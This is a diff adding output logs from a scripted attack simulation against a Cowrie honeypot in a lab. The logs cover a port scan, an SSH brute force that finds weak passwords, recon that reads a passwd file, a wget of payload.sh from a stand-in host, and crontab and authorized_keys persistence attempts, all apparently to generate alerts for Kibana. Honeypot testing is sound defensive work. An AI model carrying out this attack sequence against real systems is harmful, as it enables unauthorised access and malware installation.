@@ -1,0 +1,89 @@
+[TC1] Port scan
+Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-14 16:20 +0000
+Nmap scan report for cowrie (172.18.0.3)
+Host is up (0.00071s latency).
+rDNS record for 172.18.0.3: cowrie.honeypot-project_honeynet
+
+PORT     STATE SERVICE VERSION
+2222/tcp open  ssh     OpenSSH 9.2p1 Debian 2+deb12u3 (protocol 2.0)
+2223/tcp open  telnet  Cowrie Honeypot telnetd
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port2223-TCP:V=7.991%I=7%D=12/14%Time=6B201757%P=x86_64-pc-linux-gnu%r(
+SF:NULL,A,"\xff\xfd\x1flogin:\x20")%r(GenericLines,2F,"\xff\xfd\x1flogin:\
+SF:x20\xff\xfb\x01Password:\x20\nLogin\x20incorrect\nlogin:\x20")%r(GetReq
+SF:uest,2F,"\xff\xfd\x1flogin:\x20\xff\xfb\x01Password:\x20\nLogin\x20inco
+SF:rrect\nlogin:\x20")%r(RPCCheck,A,"\xff\xfd\x1flogin:\x20")%r(Help,17,"\
+SF:xff\xfd\x1flogin:\x20\xff\xfb\x01Password:\x20")%r(SIPOptions,C1,"\xff\
+SF:xfd\x1flogin:\x20\xff\xfb\x01Password:\x20\nLogin\x20incorrect\nlogin:\
+SF:x20Password:\x20\nLogin\x20incorrect\nlogin:\x20Password:\x20\nLogin\x2
+SF:0incorrect\nlogin:\x20Password:\x20\nLogin\x20incorrect\nlogin:\x20Pass
+SF:word:\x20\nLogin\x20incorrect\nlogin:\x20Password:\x20")%r(NCP,A,"\xff\
+SF:xfd\x1flogin:\x20")%r(tn3270,19,"\xff\xfd\x1flogin:\x20\xff\xfe\x18\xff
+SF:\xfe\x19\xff\xfc\x19\xff\xfe\0\xff\xfc\0");
+MAC Address: 5A:7F:79:D2:10:4B (Unknown)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 42.47 seconds
+[TC2] SSH brute force
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-14 16:21:16
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 40 login tries (l:5/p:8), ~10 tries per task
+[DATA] attacking ssh://cowrie:2222/
+[2222][ssh] host: cowrie   misc: (null)   login: root   password: toor
+[2222][ssh] host: cowrie   misc: (null)   login: admin   password: admin123
+[2222][ssh] host: cowrie   misc: (null)   login: ubuntu   password: ubuntu
+1 of 1 target successfully completed, 3 valid passwords found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-14 16:21:24
+[TC3] Successful login
+Warning: Permanently added '[cowrie]:2222' (ED25519) to the list of known hosts.
+root
+[TC4] Recon commands
+Warning: Permanently added '[cowrie]:2222' (ED25519) to the list of known hosts.
+Linux prod-db-01 6.1.0-21-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.1.90-1 (2024-05-03) x86_64 GNU/Linux
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
+sys:x:3:3:sys:/dev:/bin/sh
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/bin/sh
+man:x:6:12:man:/var/cache/man:/bin/sh
+lp:x:7:7:lp:/var/spool/lpd:/bin/sh
+mail:x:8:8:mail:/var/mail:/bin/sh
+news:x:9:9:news:/var/spool/news:/bin/sh
+uucp:x:10:10:uucp:/var/spool/uucp:/bin/sh
+proxy:x:13:13:proxy:/bin:/bin/sh
+www-data:x:33:33:www-data:/var/www:/bin/sh
+backup:x:34:34:backup:/var/backups:/bin/sh
+list:x:38:38:Mailing List Manager:/var/list:/bin/sh
+irc:x:39:39:ircd:/var/run/ircd:/bin/sh
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/bin/sh
+nobody:x:65534:65534:nobody:/nonexistent:/bin/sh
+libuuid:x:100:101::/var/lib/libuuid:/bin/sh
+sshd:x:101:65534::/var/run/sshd:/usr/sbin/nologin
+phil:x:1000:1000:Phil California,,,:/home/phil:/bin/bash
+uid=0(root) gid=0(root) groups=0(root)
+prod-db-01
+PID   TTY     TIME  COMMAND                     
+7342  pts/0   0:00  -bash                        
+7344  pts/0   0:00  ps                           
+[TC5] Malware download
+Warning: Permanently added '[cowrie]:2222' (ED25519) to the list of known hosts.
+--2026-12-14 16:21:25--  http://example.com/payload.sh
+Connecting to example.com:80... connected.
+HTTP request sent, awaiting response... 404 Not Found
+Length: unspecified [text/html; charset=utf-8]
+Saving to: `/root/payload.sh'
+
+  1K [>                                      ] 577          67.6K/s  eta 0s100% [======================================>] 577          67.6K/s
+
+2026-12-14 16:21:25 (67.65 KB/s) - `/root/payload.sh' saved [577/577]
+
+[TC6] Persistence attempt
+Warning: Permanently added '[cowrie]:2222' (ED25519) to the list of known hosts.
+no crontab for root
+bash: line 1: /root/.ssh/authorized_keys: No such file or directory
+[TC7] Evasion
+Warning: Permanently added '[cowrie]:2222' (ED25519) to the list of known hosts.
+Done. Check Kibana (http://localhost:5601).
